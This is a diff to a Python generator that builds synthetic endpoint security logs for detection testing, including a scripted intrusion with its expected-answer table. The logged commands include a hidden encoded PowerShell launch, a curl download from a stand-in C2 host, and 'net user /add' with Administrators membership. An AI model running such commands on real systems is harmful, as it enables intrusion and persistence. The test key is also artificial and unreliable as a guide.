@@ -1,11 +1,15 @@
 #!/usr/bin/env python3
 """Synthetic endpoint security sources: Windows Security, Sysmon, osquery, syslog, Active Directory.
 
-    generate.py --out DIR [--rows N] [--seed S]
+    generate.py --out DIR [--rows N] [--seed S] [--people P] [--days D]
 
 Deterministic, standard library only. Format of the output: ../../CONTRACTS.md section 4.
-A fixed part holds every event kind, the personas and the planted secrets; its counts do not depend
-on N. N background events are added around it, and never involve a persona.
+A fixed part holds every event kind, the personas, one incident and the planted secrets; its counts do
+not depend on N. N background events are added around it, and never involve a persona or the incident.
+
+With --people or --days (demo and load test) the background comes from P more people over D days, with
+busy and quiet users, servers and hours, and is written in slices of time: memory does not grow with N.
+Then `sensitive` in planted.json covers the fixed people and a sample of the others.
 
 Windows records have the shape windowseventlogreceiver emits with `raw: false` and `resolve_sids`
 enabled (contrib/pkg/stanza/operator/input/windows/xml.go, security.go and the receiver's
@@ -14,8 +18,10 @@ sid_enrichment_windows.go). For the Security channel that means: `message` is th
 """
 import argparse
 import base64
+import bisect
 import datetime as dt
 import hashlib
+import itertools
 import json
 import os
 import random
@@ -57,6 +63,28 @@ RENAMED_AT = dt.datetime(2026, 12, 15, 9, 30, tzinfo=UTC)
 NEAR_MISSES = ["1.2.3.4", "10.0.22621.3085", "1.3.6.1.4.1.311.2.1.12", "14.12.2026", "09:12:33", "v10.2.0.1", "FileVersion: 10.2.0.1", "FileVersion: 7.2.1.0",
                "[Convert]::FromBase64String", "[Ops]::Add(1)", "Microsoft.NET", "v4.0.30319", "0000:03:00.0", "version 3.1.4.1", "std::chrono::seconds",
                "127.0.0.1", "0.0.0.0", "8.2102.0", "22.04.5 LTS", "15.7.2"]
+# ---- the incident (Gen.incident). These accounts, machines and addresses occur nowhere else.
+VICTIM = ("tara.nguyen", "Tara Nguyen", 1140, 20140, "IT Operations", "Help Desk Analyst", "henry.osei", "WS-0177", "10.20.4.177")
+INTRUDER = ("support.sync", "Support Sync", 1301, 20301, "IT Operations", "Support", None, "SRV-MGMT01", "10.20.1.41")
+SPRAY_IP, C2_IP, C2_HOST = "192.0.2.66", "192.0.2.140", "cdn-sync.example.net"
+GATEWAY, TARGET = ("SRV-GW01", "10.20.1.40"), ("SRV-MGMT01", "10.20.1.41")
+GUESSED = [f"{a}.{b}" for a in ("anna", "brian", "claire", "derek") for b in ("adams", "baker", "carter", "dixon", "ellis", "foster", "grant", "hughes")]
+# ---- the population of --people
+FIRST = """Aaron Abigail Adrian Agnes Amir Amelia Andre Anita Arjun Astrid Beatriz Benjamin Bianca Bruno Camila Cedric Chloe Conrad Dahlia Damian Delia Diego
+Edith Elias Elena Emil Esther Fabian Farah Felix Fiona Gabriel Gemma Gideon Greta Hannah Hassan Hector Hilda Hugo Ibrahim Imogen Ines Isaac Ivana Jasper
+Jelena Joanna Jonas Julia Kamal Katya Kenji Kira Lars Leila Leon Lucia Magnus Malik Marcus Miriam Mona Naomi Nadia Nils Noor Olga Omar Oskar Petra Rafael
+Ravi Rosa Ruben Sabine Samir Selma Simon Sofia Stefan Sunita Tariq Tessa Theo Tobias Ursula Valerie Viktor Wanda Yara Yusuf""".split()
+LAST = """Abbott Acosta Ahmed Almeida Andersen Aziz Barros Bauer Becker Bennett Bergman Bianchi Bishara Blum Bosch Brandt Calloway Cardoso Castellan Chandra Cohen
+Costa Dalton Delgado Demir Drummond Duarte Eriksen Farouk Fernandes Ferrari Fontaine Fraser Gallagher Garrido Gupta Haddad Hakimi Halvorsen Hartmann Hoffman
+Horvath Ibarra Ivanov Jansen Jimenez Kaminski Kapoor Keller Khan Kowalski Kruger Larsen Lefevre Lindgren Lombardi Maddox Marchetti Matsuda Mehta Mendoza Moreau
+Nakamura Navarro Nielsen Okafor Olsen Ortega Pacheco Petrov Pereira Quigley Ramires Rasmussen Reuter Ricci Rosenthal Saito Salazar Sandoval Schmidt Shapiro
+Sorensen Suzuki Tanaka Thornton Vasquez Villanueva Vogel Wagner Weiss Whitaker Yamamoto Zeller Zhang Zimmerman""".split()
+SERVICES = "billing backup reporting monitor scanner etl search queue mailer print archive invoice sync inventory patch".split()
+JOBS = [("Engineering", ("Software Engineer", "Data Engineer", "Quality Engineer")), ("Sales", ("Account Executive", "Sales Engineer")), ("Finance", ("Financial Analyst", "Accountant")),
+        ("Support", ("Support Specialist",)), ("Marketing", ("Content Manager", "Designer")), ("IT Operations", ("Systems Administrator", "Help Desk Analyst")),
+        ("Human Resources", ("Recruiter", "HR Partner")), ("Legal", ("Counsel",))]
+MAX_PEOPLE, SAMPLE, SLICE = 8000, 100, dt.timedelta(minutes=15)
+END = dt.datetime(2026, 12, 17, tzinfo=UTC)  # of --days; the fixed part lies in the last three days
 PERSONAS = {"alice.johnson", "david.chen", "priya.raman", "maria.lopez"}
 GROUPS = {  # name -> (SID, domain, resolver type)
     "Administrators": ("S-1-5-32-544", "Builtin", "Alias"),
@@ -163,6 +191,41 @@ def parse_security(message):
     return subject, details
 
 
+def line(rec):
+    return json.dumps(rec, ensure_ascii=False, separators=(",", ":"))
+
+
+class Output:
+    """The source files. Each write() appends the events in the buffers, in order of time, and empties them."""
+    NAMES = ("windows_security.jsonl", "windows_sysmon.jsonl", "osquery_results.log", "syslog.log", "active_directory.jsonl")
+
+    def __init__(self, folder):
+        os.makedirs(folder, exist_ok=True)
+        self.files = [open(os.path.join(folder, n), "w", encoding="utf-8", newline="\n") for n in self.NAMES]
+        self.next = ({}, {})
+
+    def __enter__(self):
+        return self
+
+    def __exit__(self, *_):
+        for f in self.files:
+            f.close()
+
+    def write(self, g):
+        lines = []
+        for i, (f, rows) in enumerate(zip(self.files, (g.win, g.sysmon, g.osq, g.syslog, g.ad))):
+            rows.sort(key=lambda x: x[0])
+            if i < 2:  # record IDs rise per computer and channel
+                nxt = self.next[i]
+                for _, b in rows:
+                    nxt[b["computer"]] = b["record_id"] = nxt.get(b["computer"], 1_298_000 + 10_000 * len(nxt)) + 1
+            new = [rec if isinstance(rec, str) else line(rec) for _, rec in rows]
+            f.writelines(x + "\n" for x in new)
+            lines += new
+            rows.clear()
+        return lines
+
+
 class Gen:
     def __init__(self, seed):
         self.r = random.Random(seed)
@@ -180,6 +243,10 @@ class Gen:
         for p in NEW_HIRES:
             self.add_person(*p, "Engineering", "Software Engineer", "henry.osei", "WS-0170", "10.20.4.170")
         self.add_person(LOCAL_USER, "Kiosk Operator", 1001, 1001, "IT Operations", "Local account", None, LOCAL_HOST, "10.20.1.21", LOCAL_HOST, LOCAL_SID)
+        self.add_person(*VICTIM)
+        self.add_person(*INTRUDER)
+        self.linux = dict(self.LINUX)
+        self.windows_clients = {VICTIM[7]: VICTIM[8]}
         for host, sid in COMPUTER_SIDS.items():
             self.sid_names[sid] = ("CORP", host + "$", "Computer")
         # Priya's SID cannot be resolved on the server that logs it: only user_directory knows it.
@@ -187,7 +254,7 @@ class Gen:
         self.hashes = {k: [hashlib.new(h, ("img:" + k).encode()).hexdigest() for h in ("sha1", "md5", "sha256")]
                        for k in list(IMAGES) + ["bash", "curl-linux", "useradd", "mysqldump", "git", "zoom", "psql", "ssh"]}
         self.background = [n for n in self.people if n not in PERSONAS and "." in n and not n.startswith(("svc.", "adm."))
-                           and n not in {h[0] for h in NEW_HIRES} | {LOCAL_USER}]
+                           and n not in {h[0] for h in NEW_HIRES} | {LOCAL_USER, VICTIM[0], INTRUDER[0]}]
 
     def add_person(self, logon, full, rid, uid, dept, title, manager, host, ip, domain="CORP", prefix=DOMAIN_SID):
         self.people[logon] = dict(logon=logon, full=full, domain=domain, sid=f"{prefix}-{rid}", uid=uid, dept=dept, title=title, manager=manager,
@@ -629,11 +696,11 @@ Additional Information:
             "CreationUtcTime": self.utc(t), "User": f"CORP\\{who}"})
 
     # ---- osquery
-    LINUX = {"app01": ("ubuntu", "Ubuntu", "22.04.5 LTS", "10.20.2.21"), "web01": ("ubuntu", "Ubuntu", "22.04.5 LTS", "10.20.2.11"), "pgsql01": ("rhel", "Red Hat Enterprise Linux", "9.5", "10.20.2.12")}
+    LINUX = {"app01": ("ubuntu", "Ubuntu", "22.04.5 LTS", "10.20.2.21"), "app09": ("ubuntu", "Ubuntu", "22.04.5 LTS", "10.20.2.29"), "web01": ("ubuntu", "Ubuntu", "22.04.5 LTS", "10.20.2.11"), "pgsql01": ("rhel", "Red Hat Enterprise Linux", "9.5", "10.20.2.12")}
 
     def osquery(self, table, t, host, name, columns, action="added", logged_in=None):
         mac = host.startswith("mac-")
-        plat, osn, osv, ip = ("darwin", "macOS", "15.7.2", "10.20.5.31") if mac else self.LINUX[host]
+        plat, osn, osv, ip = ("darwin", "macOS", "15.7.2", "10.20.5.31") if mac else ("windows", "Microsoft Windows 11 Enterprise", "10.0.22631", self.windows_clients[host]) if host in self.windows_clients else self.linux[host]
         log = t + dt.timedelta(seconds=self.r.randint(5, 55))
         uid, serial = str(uuid.uuid5(uuid.NAMESPACE_DNS, host)).upper(), "SN" + hashlib.md5(host.encode()).hexdigest()[:10].upper()
         self.device_ids |= {uid, serial}
@@ -676,7 +743,7 @@ Additional Information:
         uid = "0" if who == "root" else str(self.people[who]["uid"])
         self.osquery("network_activity", t, host, "pack_endpoint_socket_events", {
             "action": action, "pid": str(self.r.randint(2000, 90000)), "path": path, "fd": str(self.r.randint(3, 40)), "auid": uid, "status": status,
-            "family": "10" if ":" in (remote or "") else "2", "protocol": proto, "local_address": local or self.LINUX[host][3], "remote_address": remote,
+            "family": "10" if ":" in (remote or "") else "2", "protocol": proto, "local_address": local or self.linux[host][3], "remote_address": remote,
             "local_port": str(lport or self.r.randint(32768, 60999)), "remote_port": str(rport), "socket": "", "time": str(int(t.timestamp())),
             "uptime": str(self.r.randint(10000, 900000)), "eid": f"{self.r.randrange(10**10):010d}", "success": "1" if status == "succeeded" else "0",
             "username": who, "sha256": self.hashes[image][2]}, logged_in=who)
@@ -685,7 +752,7 @@ Additional Information:
         uid = str(self.people[who]["uid"])
         self.osquery("network_activity", t, host, "pack_endpoint_process_open_sockets", {
             "pid": str(self.r.randint(2000, 90000)), "fd": str(self.r.randint(3, 40)), "socket": str(self.r.randint(10**5, 10**6)), "family": "2",
-            "protocol": "6", "local_address": self.LINUX[host][3], "remote_address": "10.20.2.12", "local_port": str(self.r.randint(32768, 60999)),
+            "protocol": "6", "local_address": self.linux[host][3], "remote_address": "10.20.2.12", "local_port": str(self.r.randint(32768, 60999)),
             "remote_port": "5432", "state": "ESTABLISHED", "net_namespace": "4026531840", "name": "psql", "path": "/usr/bin/psql",
             "cmdline": f"psql -h pgsql01 -U {who} claims", "uid": uid, "username": who, "sha256": self.hashes["psql"][2]}, action="snapshot", logged_in=who)
 
@@ -723,7 +790,7 @@ Additional Information:
     # ---- Active Directory
     def directory(self):
         base = dt.datetime(2026, 12, 14, 2, 0, tzinfo=UTC)
-        rows = [(p, base) for p in self.people.values() if p["logon"] not in {h[0] for h in NEW_HIRES} | {LOCAL_USER}]
+        rows = [(p, base) for p in self.people.values() if p["logon"] not in {h[0] for h in NEW_HIRES} | {LOCAL_USER, INTRUDER[0]} and p["uid"] < 30000]
         for p, exported in rows:
             changed = dt.datetime(2026, 1 + p["uid"] % 9, 11, 14, 5, p["uid"] % 60, tzinfo=UTC)
             if p["logon"] == "maria.lopez":
@@ -763,7 +830,180 @@ Additional Information:
         self.ad.append((exported, rec))
         self.count("user_directory", "active_directory")
 
+    def ad_computer(self, host, sid, when):  # no route
+        self.ad.append((when, {
+            "exportedAt": when.strftime("%Y-%m-%dT%H:%M:%SZ"), "exportServer": f"SRV-DC01.{FQDN}", "objectClass": ["top", "person", "organizationalPerson", "user", "computer"],
+            "sAMAccountType": 805306369, "objectSid": sid, "sAMAccountName": host + "$", "name": host, "dNSHostName": f"{host}.{FQDN}",
+            "distinguishedName": f"CN={host},OU=Workstations,{BASE_DN}", "operatingSystem": "Windows 11 Enterprise", "userAccountControl": 4096}))
+        self.count("unmapped_events", "active_directory")
+
     # ------------------------------------------------ content
+    def incident(self):
+        """Password spray -> one success -> encoded PowerShell -> beacon -> lateral logon -> new administrator."""
+        keep, self.r = self.r, random.Random("incident")
+        at = lambda h, m, s=0: dt.datetime(2026, 12, 16, h, m, s, self.r.randrange(10**6), tzinfo=UTC)  # noqa: E731
+        who, new, client, addr = VICTIM[0], INTRUDER[0], VICTIM[7], VICTIM[8]
+        t0 = at(2, 5)
+        accounts = GUESSED + self.background[:8]
+        for lap in range(2):  # two passwords, 41 accounts, one try each: below the lockout threshold
+            for i, name in enumerate(accounts + [who]):
+                self.logon_failed(t0 + dt.timedelta(minutes=20 * lap, seconds=25 * i), GATEWAY[0], name, SPRAY_IP, sub="0xc0000064" if name in GUESSED else "0xc000006a")
+        for i, name in enumerate(accounts[:10]):
+            self.ssh(at(2, 50, 5 * i), "web01", name, SPRAY_IP, "password", ok=False, invalid=True)
+        self.logon(at(2, 52), GATEWAY[0], who, 3, SPRAY_IP, package="NTLM")
+        self.logon(at(2, 54), client, who, 10, GATEWAY[1], client, package="Negotiate", version=3)
+        cmd = "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand " + base64.b64encode("Start-Sleep -Seconds 5; Write-Output 'demo incident'".encode("utf-16-le")).decode()
+        self.created(at(2, 58), client, who, "powershell", cmd, "C:\\Windows\\explorer.exe")
+        self.sysmon_process(at(2, 58, 1), client, who, "powershell", cmd)
+        for m in (59, 59 + 10, 59 + 20):
+            self.sysmon_net(at(2 + m // 60, m % 60), client, addr, who, "powershell", C2_IP, 443, C2_HOST)
+        self.explicit(at(3, 22), client, who, who, TARGET[0])
+        self.logon(at(3, 22, 2), TARGET[0], who, 3, addr, client)
+        self.ssh(at(3, 26), "app09", who, addr, "password")
+        self.osq_process(at(3, 27), "app09", who, "/usr/bin/curl", f"curl -s -o /tmp/.cache https://{C2_HOST}/u", image="curl-linux")
+        self.osq_socket(at(3, 27, 1), "app09", who, "connect", "/usr/bin/curl", C2_IP, 443, image="curl-linux")
+        self.created(at(3, 34), TARGET[0], who, "net", f"net user {new} {self.secret(12)} /add /domain", SYS32 + "cmd.exe", elevation="%%1937", label="S-1-16-12288")
+        self.account(at(3, 35), 4720, new, by=who)
+        self.account(at(3, 35, 30), 4722, new, by=who)
+        self.member_added(at(3, 41), TARGET[0], "Administrators", self.people[new]["sid"], "-", by=who)
+        self.logon(at(3, 48), TARGET[0], new, 3, addr, client)
+        self.ad_user(self.people[new], at(3, 35, 30).replace(microsecond=0), END + dt.timedelta(hours=2))
+        self.ad[-1][1].update(whenCreated="2026-12-16T03:35:00Z", pwdLastSet="2026-12-16T03:35:00Z", lastLogonTimestamp="2026-12-16T03:48:00Z", badPwdCount=0, logonCount=1)
+        self.r = keep
+
+    def incident_facts(self):
+        host = lambda h: {"class": "hostname", "value": f"{h}.{FQDN}"}  # noqa: E731
+        ip, user = (lambda v: {"class": "ip", "value": v}), (lambda v: {"class": "username", "value": v})
+        who, new, client = VICTIM[0], INTRUDER[0], VICTIM[7]
+        win, sysm, a, p, n, c = "windows_security", "windows_sysmon", "authentication", "process_activity", "network_activity", "account_change"
+
+        def step(name, start, end, table, source, count, equals=None, **idx):
+            return {"step": name, "from": f"2026-12-16T{start}:00Z", "to": f"2026-12-16T{end}:00Z", "table": table, "source": source, "count": count,
+                    "idx": {k + "_idx": v for k, v in idx.items()}, "equals": equals or {}}
+        return {
+            "username": who, "person_name": VICTIM[1], "sid": self.people[who]["sid"], "new_username": new, "new_sid": self.people[new]["sid"],
+            "workstation": f"{client}.{FQDN}", "workstation_ip": VICTIM[8], "gateway": f"{GATEWAY[0]}.{FQDN}", "gateway_ip": GATEWAY[1], "server": f"{TARGET[0]}.{FQDN}",
+            "linux_server": f"app09.{FQDN}", "spray_ip": SPRAY_IP, "beacon_ip": C2_IP, "beacon_hostname": C2_HOST, "sprayed_accounts": len(GUESSED) + 9,
+            "from": "2026-12-16T02:05:00Z", "to": "2026-12-16T03:49:00Z",
+            "note": "Filter: every <column>_idx in idx equals the index of its value, every column in equals has that value, source equals source. Times: from <= event_time < to.",
+            "steps": [
+                step("password spray on the gateway", "02:05", "02:50", a, win, 82, {"status_id": 2}, src_endpoint_ip=ip(SPRAY_IP), device_hostname=host(GATEWAY[0])),
+                step("password spray by ssh", "02:50", "02:52", a, "syslog", 10, {"status_id": 2}, src_endpoint_ip=ip(SPRAY_IP)),
+                step("first success", "02:52", "02:53", a, win, 1, {"status_id": 1}, src_endpoint_ip=ip(SPRAY_IP), user_name=user(who)),
+                step("remote desktop to the workstation", "02:54", "02:55", a, win, 1, {"logon_type_id": 10}, device_hostname=host(client), src_endpoint_ip=ip(GATEWAY[1]), user_name=user(who)),
+                step("encoded PowerShell (Security)", "02:58", "02:59", p, win, 1, {"process_name": "powershell.exe"}, device_hostname=host(client), user_name=user(who)),
+                step("encoded PowerShell (Sysmon)", "02:58", "02:59", p, sysm, 1, {"process_name": "powershell.exe"}, device_hostname=host(client), user_name=user(who)),
+                step("beacon from the workstation", "02:59", "03:20", n, sysm, 3, {"dst_endpoint_port": 443}, device_hostname=host(client), dst_endpoint_ip=ip(C2_IP), dst_endpoint_hostname={"class": "hostname", "value": C2_HOST}),
+                step("explicit credentials", "03:22", "03:23", a, win, 1, {"metadata_event_code": "4648"}, device_hostname=host(client), dst_endpoint_hostname=host(TARGET[0])),
+                step("lateral logon to the server", "03:22", "03:23", a, win, 1, {"logon_type_id": 3}, device_hostname=host(TARGET[0]), src_endpoint_ip=ip(VICTIM[8]), src_endpoint_hostname=host(client), user_name=user(who)),
+                step("lateral logon to Linux", "03:26", "03:27", a, "syslog", 1, {"status_id": 1}, device_hostname=host("app09"), src_endpoint_ip=ip(VICTIM[8]), user_name=user(who)),
+                step("download on Linux", "03:27", "03:28", p, "osquery", 1, {"process_name": "curl"}, device_hostname=host("app09"), user_name=user(who)),
+                step("connection from Linux", "03:27", "03:28", n, "osquery", 1, None, device_hostname=host("app09"), dst_endpoint_ip=ip(C2_IP)),
+                step("net user /add", "03:34", "03:35", p, win, 1, {"process_name": "net.exe"}, device_hostname=host(TARGET[0]), user_name=user(who)),
+                step("account created", "03:35", "03:36", c, win, 1, {"activity_name": "Create"}, actor_user_name=user(who), user_name=user(new)),
+                step("account enabled", "03:35", "03:36", c, win, 1, {"activity_name": "Enable"}, actor_user_name=user(who), user_name=user(new)),
+                step("added to Administrators", "03:41", "03:42", c, win, 1, {"group_name": "Administrators"}, actor_user_name=user(who), user_name=user(new), device_hostname=host(TARGET[0])),
+                step("logon of the new account", "03:48", "03:49", a, win, 1, {"status_id": 1}, user_name=user(new), device_hostname=host(TARGET[0]), src_endpoint_ip=ip(VICTIM[8]))],
+            "rows_by_user_name_idx": {a: {win: 6, "syslog": 1}, p: {win: 2, sysm: 1, "osquery": 1}, n: {sysm: 3, "osquery": 1}, "user_directory": {"active_directory": 1}},
+            "rows_by_actor_user_name_idx": {a: {win: 1}, c: {win: 3}},
+            "rows_by_new_user_name_idx": {a: {win: 1}, c: {win: 3}, "user_directory": {"active_directory": 1}},
+            "rows_by_new_user_sid_idx": {a: {win: 1}, c: {win: 3}, "user_directory": {"active_directory": 1}},
+        }
+
+    # ---- population and background of --people / --days
+    def populate(self, people):
+        """More people, each with a workstation. All are in the directory export and in a host inventory (osquery, no route)."""
+        r = random.Random(f"population:{people}")
+        taken = {p["full"] for p in self.people.values()}
+        names = [f"{a} {b}" for a in FIRST for b in LAST if f"{a} {b}" not in taken]
+        r.shuffle(names)
+        self.servers = list(SERVERS)[:2] + [f"SRV-{k}{i:02d}" for i in range(1, 7) for k in ("FILE", "APP", "PRINT", "WEB", "SQL") if (k, i) not in (("FILE", 1), ("SQL", 1), ("APP", 1))]
+        self.linux.update({f"{k}{i:02d}": ("ubuntu", "Ubuntu", "22.04.5 LTS", f"10.20.3.{j * 20 + i}") for j, (k, n) in enumerate((("web", 9), ("app", 9), ("pgsql", 5))) for i in range(2, n) if (k, i) != ("app", 9)})
+        self.linux_pick = ["web01", "pgsql01"] + [h for h in self.linux if h not in self.LINUX]
+        self.humans, self.services = list(self.background), ["svc.sqlbackup", "svc.deploy"]
+        for i in range(people):
+            service = i % 50 == 49
+            n = i // 50
+            name = f"{SERVICES[n % len(SERVICES)].title()} Service {n // len(SERVICES) + 1:02d}" if service else names[i]
+            logon = f"svc.{SERVICES[n % len(SERVICES)]}{n // len(SERVICES) + 1:02d}" if service else name.lower().replace(" ", ".")
+            dept, titles = JOBS[5] if service else JOBS[min(int(r.expovariate(0.45)), len(JOBS) - 1)]
+            host, ip = f"WS-{1000 + i}", f"10.20.{16 + i // 250}.{1 + i % 250}"
+            boss = "carol.white" if service else r.choice(self.humans[-40:]) if i > 40 else "henry.osei"
+            self.add_person(logon, name, 10000 + i, 30000 + i, dept, "Service account" if service else r.choice(titles), boss, host, ip)
+            (self.services if service else self.humans).append(logon)
+            self.windows_clients[host] = ip
+        cum = lambda ws: list(itertools.accumulate(ws))  # noqa: E731
+        self.weights = {"humans": cum(r.lognormvariate(0, 0.9) for _ in self.humans), "services": cum(1 / (i + 1) for i in range(len(self.services))),
+                        "servers": cum(1 / (i + 1) ** 1.2 for i in range(len(self.servers))), "linux_pick": cum(1 / (i + 1) ** 0.8 for i in range(len(self.linux_pick)))}
+        self.new_people = [p for p in self.people.values() if p["uid"] >= 30000]
+
+    def export_population(self, people):
+        base = dt.datetime(2026, 12, 14, 2, 0, tzinfo=UTC)
+        for p in people:
+            i = p["uid"] - 30000
+            self.ad_user(p, dt.datetime(2026, 1 + i % 9, 1 + i % 28, 14, 5, i % 60, tzinfo=UTC), base)
+            self.ad_computer(p["host"], f"{DOMAIN_SID}-{50000 + i}", base)
+            self.osquery("unmapped_events", base + dt.timedelta(minutes=30, seconds=i % 1800), p["host"], "pack_endpoint_system_info", {
+                "computer_name": p["host"], "hostname": f"{p['host']}.{FQDN}", "cpu_logical_cores": "8", "physical_memory": "34359738368", "hardware_vendor": "Example Hardware", "hardware_model": "Model 14"})
+
+    def pick(self, kind):
+        w = self.weights[kind]
+        return getattr(self, kind)[bisect.bisect_left(w, self.r.random() * w[-1])]
+
+    @staticmethod
+    def load(t):
+        """Relative activity of people at time t (UTC): office hours, evenings, nights, weekends."""
+        h = 1.0 if 8 <= t.hour < 17 else 0.35 if t.hour in (7, 17, 18) else 0.12 if 19 <= t.hour < 23 else 0.03
+        return h * (0.08 if t.weekday() >= 5 else 1)
+
+    def demo_event(self, start, people_share):
+        t = start + dt.timedelta(microseconds=self.r.randrange(int(SLICE.total_seconds()) * 1_000_000))
+        if self.r.random() < people_share:
+            return self.noise(t, self.pick("humans"))
+        r, who = self.r, self.pick("services")
+        p, x = self.people[who], r.random()
+        if x < 0.5:
+            self.logon(t, self.pick("servers"), who, 3, p["ip"])
+        elif x < 0.7:
+            self.logoff(t, self.pick("servers"), who)
+        elif x < 0.8:
+            self.sysmon_process(t, self.pick("servers"), who, "sqlbackup", f"sqlbackup.exe --out=D:\\backup\\{t:%Y%m%d} --quiet", parent="svchost")
+        elif x < 0.9:
+            self.osq_process(t, self.pick("linux_pick"), who, "/usr/bin/psql", "psql -h pgsql01 -c 'select 1' claims", image="psql")
+        else:
+            self.osq_socket(t, self.pick("linux_pick"), who, "connect", "/usr/bin/psql", "10.20.2.12", 5432, image="psql")
+
+    def stream(self, out, rows, days):
+        """Fixed events and background, merged slice by slice."""
+        starts = [END - dt.timedelta(days=days) + i * SLICE for i in range(int(dt.timedelta(days=days) / SLICE))]
+        service = 0.1
+        cum = list(itertools.accumulate(self.load(t) + service for t in starts))
+        buffers = (self.win, self.sysmon, self.osq, self.syslog, self.ad)
+        fixed = [sorted(b, key=lambda x: x[0]) for b in buffers]
+        done = [0] * len(buffers)
+        before = 0
+
+        def upto(t):
+            for i, (b, f) in enumerate(zip(buffers, fixed)):
+                k = done[i]
+                while k < len(f) and (t is None or f[k][0] < t):
+                    k += 1
+                b.extend(f[done[i]:k])
+                done[i] = k
+        for b in buffers:
+            b.clear()
+        with Output(out) as o:
+            for t, c in zip(starts, cum):
+                upto(t + SLICE)
+                n = int(rows * c / cum[-1])
+                share = self.load(t) / (self.load(t) + service)
+                for _ in range(n - before):
+                    self.demo_event(t, share)
+                before = n
+                o.write(self)
+            upto(None)
+            o.write(self)
+
     def personas(self):
         at = lambda h, m=0, s=0, day=14: dt.datetime(2026, 12, day, h, m, s, self.r.randrange(10**6), tzinfo=UTC)  # noqa: E731
         a = self.people["alice.johnson"]
@@ -931,64 +1171,57 @@ Additional Information:
         self.log("account_change", t, host, "usermod", pid, 86, f"add '{who}' to group '{group}'", self.SD)
         self.log("unmapped_events", t, host, "usermod", pid, 86, f"add '{who}' to shadow group '{group}'", self.SD)
 
-    def noise(self):
-        r, t = self.r, self.when()
-        who = r.choice(self.background)
-        p, lin = self.people[who], r.choice(["web01", "pgsql01"])
+    def noise(self, t=None, who=None):
+        """One background event; with t and who: of the population."""
+        r, demo = self.r, who is not None
+        t = t or self.when()
+        who = who or r.choice(self.background)
+        p, lin = self.people[who], self.pick("linux_pick") if demo else r.choice(["web01", "pgsql01"])
+        server = (lambda: self.pick("servers")) if demo else (lambda: r.choice(["SRV-FILE01", "SRV-DC01"]))
+        site = (lambda: r.choice(["mail", "mail", "login", "cdn", "files", "api"]) + ".example.com") if demo else (lambda: "mail.example.com")
+        rare = 0.03 if demo else 1  # lockouts and group changes, relative to the small default set
         doc = f"C:\\Users\\{who}\\Documents\\{r.choice(['plan', 'notes', 'budget'])}.xlsx"
         kinds = [
-            (20, lambda: self.logon(t, r.choice(["SRV-FILE01", "SRV-DC01"]), who, 3, p["ip"])),
+            (20, lambda: self.logon(t, server(), who, 3, p["ip"])),
             (4, lambda: self.logon(t, p["host"], who, 2, "127.0.0.1", p["host"], package="Negotiate")),
-            (12, lambda: self.logoff(t, r.choice(["SRV-FILE01", "SRV-DC01"]), who)),
+            (12, lambda: self.logoff(t, server(), who)),
             (3, lambda: self.logon_failed(t, p["host"], who, "127.0.0.1", p["host"], 2)),
             (2, lambda: self.explicit(t, p["host"], who, "svc.sqlbackup", "SRV-SQL01")),
             (12, lambda: self.created(t, p["host"], who, "outlook", f'"{IMAGES["outlook"][0]}" /safe "{doc}"', "C:\\Windows\\explorer.exe")),
             (12, lambda: self.sysmon_process(t, p["host"], who, r.choice(["cmd", "powershell"]), f'cmd.exe /c copy "{doc}" \\\\SRV-FILE01\\home$\\{who}\\', parent="outlook")),
-            (12, lambda: self.sysmon_net(t, p["host"], p["ip"], who, r.choice(["teams", "outlook"]), f"198.51.100.{r.randint(20, 90)}", 443, "mail.example.com")),
+            (12, lambda: self.sysmon_net(t, p["host"], p["ip"], who, r.choice(["teams", "outlook"]), f"198.51.100.{r.randint(20, 90)}", 443, site())),
             (6, lambda: self.ssh(t, lin, who, p["ip"])),
             (3, lambda: self.sudo(t, lin, who, r.choice(["/usr/bin/apt update", "/usr/bin/journalctl -u nginx", "/usr/bin/tail /var/log/syslog"]))),
             (8, lambda: self.osq_process(t, lin, who, "/usr/bin/git", f"git -C /home/{who}/repo fetch", image="git")),
             (6, lambda: self.osq_socket(t, lin, who, "connect", "/usr/bin/curl", f"203.0.113.{r.randint(100, 200)}", 443, image="curl-linux")),
             (2, lambda: self.special_logon(t, "SRV-DC01", "adm.jwalker")),
             (1, lambda: self.sysmon_file(t, p["host"], who)),
-            (1, lambda: self.account(t, 4740, who, by=None)),
-            (1, lambda: self.member_added(t, "SRV-DC01", r.choice(["GRP-VPN-Users", "GRP-Finance-RW"]), p["sid"], self.dn(p["full"]))),
+            (rare, lambda: self.account(t, 4740, who, by=None)),
+            (rare, lambda: self.member_added(t, "SRV-DC01", r.choice(["GRP-VPN-Users", "GRP-Finance-RW"]), p["sid"], self.dn(p["full"]))),
             (1, lambda: self.log("unmapped_events", t, lin, "CRON", r.randint(1000, 60000), 78, "pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)")),
         ]
         r.choices([k for _, k in kinds], [n for n, _ in kinds])[0]()
 
     # ------------------------------------------------ output
     def write(self, out):
-        os.makedirs(out, exist_ok=True)
-        for rows in (self.win, self.sysmon):  # record IDs rise per computer and channel
-            rows.sort(key=lambda x: x[0])
-            nxt = {}
-            for _, b in rows:
-                nxt[b["computer"]] = b["record_id"] = nxt.get(b["computer"], 1_298_000 + 10_000 * len(nxt)) + 1
-        files = {"windows_security.jsonl": self.win, "windows_sysmon.jsonl": self.sysmon, "osquery_results.log": self.osq,
-                 "syslog.log": self.syslog, "active_directory.jsonl": self.ad}
-        written = []
-        for name, rows in files.items():
-            rows.sort(key=lambda x: x[0])
-            with open(os.path.join(out, name), "w", encoding="utf-8", newline="\n") as f:
-                for _, rec in rows:
-                    written.append(rec if isinstance(rec, str) else json.dumps(rec, ensure_ascii=False, separators=(",", ":")))
-                    f.write(written[-1] + "\n")
-        with open(os.path.join(out, "planted.json"), "w", encoding="utf-8", newline="\n") as f:
-            json.dump(self.planted("\n".join(written).lower()), f, indent=2, sort_keys=True)
-            f.write("\n")
+        with Output(out) as o:
+            return "\n".join(o.write(self)).lower()
+
+    def text(self):
+        """The events made so far, as text, in lower case."""
+        return "\n".join(rec if isinstance(rec, str) else line(rec) for rows in (self.win, self.sysmon, self.osq, self.syslog, self.ad) for _, rec in rows).lower()
 
     def planted(self, written):
         """written: the source files. Only values that occur in them are listed."""
-        everyone = list(self.people.values())
+        everyone = [p for p in self.people.values() if p["uid"] < 30000 + SAMPLE]
         full = lambda h: f"{h}.{FQDN}"  # noqa: E731
-        machines = [p["host"] for p in everyone] + list(SERVERS) + list(self.LINUX) + ["SRV-APP01", "WS-0171", "mac-0104", "mac-0109"]
-        outside = ["KALI-VM7", "WIN-TEST", "SCANNER01"] + [h + ".example.com" for h in ("api", "cdn", "mail", "login", "files")]
